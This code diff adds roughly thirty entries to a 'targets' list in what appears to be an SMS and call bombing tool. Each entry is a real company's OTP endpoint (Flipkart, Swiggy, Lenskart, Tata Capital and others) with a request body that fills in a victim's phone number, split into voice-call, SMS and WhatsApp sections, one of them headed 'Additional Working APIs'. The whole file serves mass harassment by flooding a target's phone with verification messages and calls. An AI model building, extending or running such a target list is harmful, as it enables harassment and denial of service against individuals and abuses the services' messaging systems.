@@ -20,6 +20,45 @@ function targets(num) {
   const a = (name, type, url, method, headers, body) => ({ name, type, url, method, headers, body });
 
   return [
+    // === CALL APIs ===
+a("Tata Capital Voice Call","Call","https://mobapp.tatacapital.com/DLPDelegator/authentication/mobile/v0.1/sendOtpOnVoice","POST",{"Content-Type":"application/json"},J({"phone":n,"isOtpViaCallAtLogin":"true"})),
+a("1MG Voice Call","Call","https://www.1mg.com/auth_api/v6/create_token","POST",{"Content-Type":"application/json"},J({"number":n,"otp_on_call":true})),
+a("Swiggy Call Verification","Call","https://profile.swiggy.com/api/v3/app/request_call_verification","POST",{"Content-Type":"application/json"},J({"mobile":n})),
+a("Flipkart Voice Call","Call","https://www.flipkart.com/api/6/user/voice-otp/generate","POST",{"Content-Type":"application/json"},J({"mobile":n})),
+a("Zivame Voice Call","Call","https://api.zivame.com/v2/customer/login/send-otp","POST",{"Content-Type":"application/json"},J({"phone_number":n,"otp_type":"voice"})),
+
+// === SMS APIs ===
+a("Lenskart SMS","SMS","https://api-gateway.juno.lenskart.com/v3/customers/sendOtp","POST",{"Content-Type":"application/json"},J({"phoneCode":"+91","telephone":n})),
+a("PharmEasy SMS","SMS","https://pharmeasy.in/api/v2/auth/send-otp","POST",{"Content-Type":"application/json"},J({"phone":n})),
+a("Snitch SMS","SMS","https://mxemjhp3rt.ap-south-1.awsapprunner.com/auth/otps/v2","POST",{"Content-Type":"application/json"},J({"mobile_number":`+91${n}`})),
+a("ShipRocket SMS","SMS","https://sr-wave-api.shiprocket.in/v1/customer/auth/otp/send","POST",{"Content-Type":"application/json"},J({"mobileNumber":n})),
+a("GoKwik SMS","SMS","https://gkx.gokwik.co/v3/gkstrict/auth/otp/send","POST",{"Content-Type":"application/json"},J({"phone":n,"country":"in"})),
+a("NewMe SMS","SMS","https://prodapi.newme.asia/web/otp/request","POST",{"Content-Type":"application/json"},J({"mobile_number":n,"resend_otp_request":true})),
+
+// === WhatsApp APIs ===
+a("KPN WhatsApp","WhatsApp","https://api.kpnfresh.com/s/authn/api/v1/otp-generate","POST",{"Content-Type":"application/json"},J({"notification_channel":"WHATSAPP","phone_number":{"country_code":"+91","number":n}})),
+a("Rappi WhatsApp","WhatsApp","https://services.mxgrability.rappi.com/api/rappi-authentication/login/whatsapp/create","POST",{"Content-Type":"application/json"},J({"country_code":"+91","phone":n})),
+a("Eka Care WhatsApp","WhatsApp","https://auth.eka.care/auth/init","POST",{"Content-Type":"application/json"},J({"payload":{"allowWhatsapp":true,"mobile":`+91${n}`},"type":"mobile"})),
+
+// === Additional Working APIs ===
+a("Wakefit SMS","SMS","https://api.wakefit.co/api/consumer-sms-otp/","POST",{"Content-Type":"application/json"},J({"mobile":n})),
+a("Hungama OTP","SMS","https://communication.api.hungama.com/v1/communication/otp","POST",{"Content-Type":"application/json"},J({"mobileNo":n,"countryCode":"+91","appCode":"un","messageId":"1","device":"web"})),
+a("Doubtnut","SMS","https://api.doubtnut.com/v4/student/login","POST",{"Content-Type":"application/json"},J({"phone_number":n,"language":"en"})),
+a("PenPencil","SMS","https://api.penpencil.co/v1/users/resend-otp?smsType=1","POST",{"Content-Type":"application/json"},J({"organizationId":"5eb393ee95fab7468a79d189","mobile":n})),
+a("BeepKart","SMS","https://api.beepkart.com/buyer/api/v2/public/leads/buyer/otp","POST",{"Content-Type":"application/json"},J({"phone":n,"city":362})),
+a("Smytten","SMS","https://route.smytten.com/discover_user/NewDeviceDetails/addNewOtpCode","POST",{"Content-Type":"application/json"},J({"phone":n,"email":"test@example.com"})),
+a("MyHubble Money","SMS","https://api.myhubble.money/v1/auth/otp/generate","POST",{"Content-Type":"application/json"},J({"phoneNumber":n,"channel":"SMS"})),
+a("Housing.com","SMS","https://login.housing.com/api/v2/send-otp","POST",{"Content-Type":"application/json"},J({"phone":n,"country_url_name":"in"})),
+a("RentoMojo","SMS","https://www.rentomojo.com/api/RMUsers/isNumberRegistered","POST",{"Content-Type":"application/json"},J({"phone":n})),
+a("Khatabook","SMS","https://api.khatabook.com/v1/auth/request-otp","POST",{"Content-Type":"application/json"},J({"phone":n,"app_signature":"wk+avHrHZf2"})),
+a("Animall","SMS","https://animall.in/zap/auth/login","POST",{"Content-Type":"application/json"},J({"phone":n,"signupPlatform":"NATIVE_ANDROID"})),
+a("Cosmofeed","SMS","https://prod.api.cosmofeed.com/api/user/authenticate","POST",{"Content-Type":"application/json"},J({"phone":n,"version":"1.4.28"})),
+a("Spencer's","SMS","https://jiffy.spencers.in/user/auth/otp/send","POST",{"Content-Type":"application/json"},J({"mobile":n})),
+a("Shopper's Stop","SMS","https://www.shoppersstop.com/services/v2_1/ssl/sendOTP/OB","POST",{"Content-Type":"application/json"},J({"mobile":n,"type":"SIGNIN_WITH_MOBILE"})),
+a("Lifestyle Stores","SMS","https://www.lifestylestores.com/in/en/mobilelogin/sendOTP","POST",{"Content-Type":"application/json"},J({"signInMobile":n,"channel":"sms"})),
+a("PokerBaazi","SMS","https://nxtgenapi.pokerbaazi.com/oauth/user/send-otp","POST",{"Content-Type":"application/json"},J({"mobile":n,"mfa_channels":"phno"})),
+a("My11Circle","SMS","https://www.my11circle.com/api/fl/auth/v3/getOtp","POST",{"Content-Type":"application/json"},J({"mobile":n,"mfa_channels":"phno"})),
+a("RummyCircle","SMS","https://www.rummycircle.com/api/fl/auth/v3/getOtp","POST",{"Content-Type":"application/json"},J({"mobile":n,"isPlaycircle":false})),
     a("Unacademy","SMS","https://unacademy.com/api/v3/user/user_check/?enable-email=true","POST",{"accept":"*/*","accept-language":"en-US,en;q=0.9","content-type":"application/json"},J({"phone":n,"country_code":"IN","otp_type":1,"email":"","send_otp":true,"is_un_teach_user":false})),
     a("Api","SMS","https://api.pagarbook.com/auth/phone/otp/request?otpSize=6","POST",{"accept":"application/json, text/plain, */*","accept-language":"en-US,en;q=0.9","content-type":"application/json","deviceid":"28fc61a3-5680-44bd-92cd-2de2a380ac92"},J({"phone":n,"language":1})),
     a("Oidc","SMS","https://oidc.agrevolution.in/auth/realms/dehaat/custom/sendOTP","POST",{"accept":"application/json, text/plain, */*","accept-language":"en-US,en;q=0.9","content-type":"application/json"},J({"mobile_number":n,"client_id":"kisan-app"})),
